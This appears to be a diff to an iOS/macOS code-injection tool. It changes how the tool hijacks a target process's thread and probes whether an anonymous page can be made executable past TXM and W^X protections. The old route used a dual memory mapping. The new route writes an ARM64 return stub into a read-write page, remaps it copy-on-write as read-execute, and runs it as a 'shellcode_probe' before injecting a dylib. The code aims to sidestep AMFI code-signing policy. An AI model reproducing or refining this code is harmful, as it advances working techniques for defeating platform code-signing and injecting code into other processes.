@@ -11881,125 +11881,101 @@ static BOOL RCDuoInjectDylibBodyLocal(
             (const uint8_t *)(uintptr_t)pathBuf, strlen(pathBuf) + 1,
             setjmpFn, logger, &operationError)) goto cleanup;
 
-    /* Probe whether TXM allows executing an anonymous page through a second
-     * executable mapping (the classic W^X dual-map JIT layout).  If this
-     * works we can execute a small in-target loader/hook without touching
-     * AMFI's read-only policy data. */
+    /* Probe whether TXM allows executing an anonymous page through a COW
+     * remap with RX protections (mach_vm_remap_new: in/out cur/max prot). */
     {
-        uint64_t mmeFn = 0, mvmFn = 0, taskSelfSym = 0, memcpyFn = 0;
-        (void)RCDuoResolveRemoteSymbol("mach_make_memory_entry_64", &mmeFn, NULL);
-        (void)RCDuoResolveRemoteSymbol("mach_vm_map", &mvmFn, NULL);
+        uint64_t remapFn = 0, taskSelfSym = 0;
+        (void)RCDuoResolveRemoteSymbol("mach_vm_remap_new", &remapFn, NULL);
+        if (!remapFn)
+            (void)RCDuoResolveRemoteSymbol("_kernelrpc_mach_vm_remap_new",
+                                           &remapFn, NULL);
         (void)RCDuoResolveRemoteSymbol("mach_task_self_", &taskSelfSym, NULL);
-        (void)RCDuoResolveRemoteSymbol("memcpy", &memcpyFn, NULL);
         uint64_t taskPort = 0;
-        if (mmeFn && mvmFn && taskSelfSym) {
+        if (remapFn && taskSelfSym) {
             uint8_t pb[4] = {0};
             if (RCDuoReadTargetMemoryViaAperture(targetProc,
                     taskSelfSym, pb, 4, logger, NULL))
                 memcpy(&taskPort, pb, 4);
         }
-        uint64_t rxPage = 0, stkPage = 0;
+        uint64_t rwPage = 0, stkPage = 0;
         if (taskPort && mmapFn) {
-            uint64_t rxArgs[6] = { 0, 0x4000, 5 /* R|X */,
+            uint64_t rwArgs[6] = { 0, 0x4000, 3 /* R|W */,
                 0x1002 /* PRIVATE|ANON */, (uint64_t)-1, 0 };
             if (!RCDuoRemoteDispatch(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, mmapFn, rxArgs, 6, NULL, 0, &rxPage,
-                    logger, &operationError, @"probe-mmap-rx-anon")) {
-                rxPage = 0;
-            }
-            rxPage &= kDuoUserVAMask;
-            uint64_t stkArgs[6] = { 0, 0x4000, 3 /* R|W */,
-                0x1002 /* PRIVATE|ANON */, (uint64_t)-1, 0 };
-            if (rxPage && !RCDuoRemoteDispatch(signer, targetThread,
+                    pendingActive, mmapFn, rwArgs, 6, NULL, 0, &rwPage,
+                    logger, &operationError, @"probe-mmap-rw")) rwPage = 0;
+            rwPage &= kDuoUserVAMask;
+            if (rwPage && !RCDuoRemoteDispatch(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, mmapFn, stkArgs, 6, NULL, 0, &stkPage,
-                    logger, &operationError, @"probe-mmap-stk")) {
-                stkPage = 0;
-            }
+                    pendingActive, mmapFn, rwArgs, 6, NULL, 0, &stkPage,
+                    logger, &operationError, @"probe-mmap-stk")) stkPage = 0;
             stkPage &= kDuoUserVAMask;
         }
         RCLog(logger,
-              @"RC DUO INJECT shellcode_probe step=prep rx=0x%016llx stk=0x%016llx task=0x%x mme=0x%016llx mvm=0x%016llx",
-              (unsigned long long)rxPage, (unsigned long long)stkPage,
-              taskPort, (unsigned long long)mmeFn, (unsigned long long)mvmFn);
-        if (taskPort && rxPage && stkPage) {
-            uint64_t sizeVal = 0x4000, zeroVal = 0;
+              @"RC DUO INJECT shellcode_probe step=prep rw=0x%016llx stk=0x%016llx task=0x%x remap=0x%016llx",
+              (unsigned long long)rwPage, (unsigned long long)stkPage,
+              taskPort, (unsigned long long)remapFn);
+        if (taskPort && rwPage && stkPage && remapFn) {
+            uint8_t retCode[8] = { 0xc0, 0x03, 0x5f, 0xd6, 0, 0, 0, 0 };
+            uint64_t zeroVal = 0, curVal = 5, maxVal = 5;
             BOOL prepOK = RCDuoRemoteSpill(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, scratch + 0x200,
-                    (const uint8_t *)&sizeVal, 8, setjmpFn, logger,
+                    pendingActive, rwPage, retCode, 4, setjmpFn, logger,
                     &operationError) &&
                 RCDuoRemoteSpill(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
                     pendingActive, scratch + 0x220,
                     (const uint8_t *)&zeroVal, 8, setjmpFn, logger,
-                    &operationError);
-            uint64_t mmeRet = ~0ULL;
-            /* Source mapping is R|X, so ask for R|X on the memory entry. */
-            uint64_t mmeArgs[6] = { taskPort, scratch + 0x200, rxPage,
-                5 /* R|X */, scratch + 0x210, 0 };
-            BOOL mmeOK = prepOK && RCDuoRemoteDispatch(signer, targetThread,
-                targetOriginalOptions, exceptionPort, pending, pendingActive,
-                mmeFn, mmeArgs, 6, NULL, 0, &mmeRet, logger,
-                &operationError, @"probe-mme64");
-            uint32_t objPort = 0;
-            uint8_t portBuf[4] = {0};
-            if (mmeOK && RCDuoReadTargetMemoryViaAperture(targetProc,
-                    scratch + 0x210, portBuf, 4, logger, NULL))
-                memcpy(&objPort, portBuf, 4);
-            RCLog(logger,
-                  @"RC DUO INJECT shellcode_probe step=mme64 ok=%d ret=0x%llx obj_port=0x%x",
-                  mmeOK, (unsigned long long)mmeRet, objPort);
-            if (mmeOK && objPort) {
-                uint64_t stackArgs[3] = { 3 /* R|W */, 3 /* R|W */, 0 };
-                uint64_t stackPtr = stkPage + 0x3800;
-                BOOL stkSpillOK = RCDuoRemoteSpill(signer, targetThread,
+                    &operationError) &&
+                RCDuoRemoteSpill(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, stackPtr, (const uint8_t *)stackArgs,
-                    24, setjmpFn, logger, &operationError);
-                uint64_t mvmArgs[8] = { taskPort, scratch + 0x220, 0x4000,
-                    0, 1 /* VM_FLAGS_ANYWHERE */, (uint64_t)objPort, 0,
-                    0 /* copy */ };
-                uint64_t savedSP = pending->state.sp;
-                uint64_t mvmRet = ~0ULL;
-                BOOL mvmOK = stkSpillOK && RCDuoRemoteDispatchArgs(
-                    signer, targetThread, targetOriginalOptions,
-                    exceptionPort, pending, pendingActive, mvmFn,
-                    mvmArgs, 8, NULL, 0, NO, stackPtr, &mvmRet, logger,
-                    &operationError, @"probe-mach-vm-map-rw-alias");
-                pending->state.sp = savedSP;
-                uint64_t rwAlias = 0;
-                uint8_t rwb[8] = {0};
-                if (mvmOK && RCDuoReadTargetMemoryViaAperture(targetProc,
-                        scratch + 0x220, rwb, 8, logger, NULL))
-                    memcpy(&rwAlias, rwb, 8);
+                    pendingActive, scratch + 0x280,
+                    (const uint8_t *)&curVal, 8, setjmpFn, logger,
+                    &operationError) &&
+                RCDuoRemoteSpill(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, scratch + 0x2e0,
+                    (const uint8_t *)&maxVal, 8, setjmpFn, logger,
+                    &operationError);
+            uint64_t stackArgs[3] = { scratch + 0x280, scratch + 0x2e0,
+                2 /* VM_INHERIT_NONE */ };
+            uint64_t stackPtr = stkPage + 0x3800;
+            BOOL stkSpillOK = prepOK && RCDuoRemoteSpill(signer,
+                targetThread, targetOriginalOptions, exceptionPort, pending,
+                pendingActive, stackPtr, (const uint8_t *)stackArgs, 24,
+                setjmpFn, logger, &operationError);
+            uint64_t remapArgs[8] = { taskPort, scratch + 0x220, 0x4000,
+                0, 1 /* VM_FLAGS_ANYWHERE */, taskPort, rwPage,
+                1 /* copy=TRUE (COW snapshot) */ };
+            uint64_t savedSP = pending->state.sp;
+            uint64_t remapRet = ~0ULL;
+            BOOL remapOK = stkSpillOK && RCDuoRemoteDispatchArgs(signer,
+                targetThread, targetOriginalOptions, exceptionPort, pending,
+                pendingActive, remapFn, remapArgs, 8, NULL, 0, NO, stackPtr,
+                &remapRet, logger, &operationError,
+                @"probe-mach-vm-remap-new-rx");
+            pending->state.sp = savedSP;
+            uint64_t rxPage = 0;
+            uint8_t rxb[8] = {0};
+            if (remapOK && RCDuoReadTargetMemoryViaAperture(targetProc,
+                    scratch + 0x220, rxb, 8, logger, NULL))
+                memcpy(&rxPage, rxb, 8);
+            RCLog(logger,
+                  @"RC DUO INJECT shellcode_probe step=remap_new ok=%d ret=0x%llx rx=0x%016llx",
+                  remapOK, (unsigned long long)remapRet,
+                  (unsigned long long)rxPage);
+            if (remapOK && rxPage) {
+                uint64_t callArgs[4] = { 0x1234, 0, 0, 0 };
+                uint64_t shellRet = 0;
+                BOOL shellOK = RCDuoRemoteDispatchArgs(signer,
+                    targetThread, targetOriginalOptions, exceptionPort,
+                    pending, pendingActive, rxPage, callArgs, 4, NULL, 0,
+                    YES, 0, &shellRet, logger, &operationError,
+                    @"probe-exec-anon-rx");
                 RCLog(logger,
-                      @"RC DUO INJECT shellcode_probe step=mach_vm_map ok=%d ret=0x%llx rw_alias=0x%016llx",
-                      mvmOK, (unsigned long long)mvmRet,
-                      (unsigned long long)rwAlias);
-                if (mvmOK && rwAlias) {
-                    uint8_t retCode[8] = { 0xc0, 0x03, 0x5f, 0xd6, 0, 0, 0, 0 };
-                    BOOL writeOK = RCDuoRemoteSpill(signer, targetThread,
-                        targetOriginalOptions, exceptionPort, pending,
-                        pendingActive, rwAlias, retCode, 4, setjmpFn, logger,
-                        &operationError);
-                    RCLog(logger,
-                          @"RC DUO INJECT shellcode_probe step=write_rw_alias ok=%d",
-                          writeOK);
-                    if (writeOK) {
-                        uint64_t callArgs[4] = { 0x1234, 0, 0, 0 };
-                        uint64_t shellRet = 0;
-                        BOOL shellOK = RCDuoRemoteDispatchArgs(signer,
-                            targetThread, targetOriginalOptions,
-                            exceptionPort, pending, pendingActive, rxPage,
-                            callArgs, 4, NULL, 0, YES, 0, &shellRet, logger,
-                            &operationError, @"probe-exec-anon-rx");
-                        RCLog(logger,
-                              @"RC DUO INJECT shellcode_probe exec_ok=%d ret=0x%llx expected=0x1234",
-                              shellOK, (unsigned long long)shellRet);
-                    }
-                }
+                      @"RC DUO INJECT shellcode_probe exec_ok=%d ret=0x%llx expected=0x1234",
+                      shellOK, (unsigned long long)shellRet);
             }
         }
         /* Clear any probe error before the real dlopen attempt. */
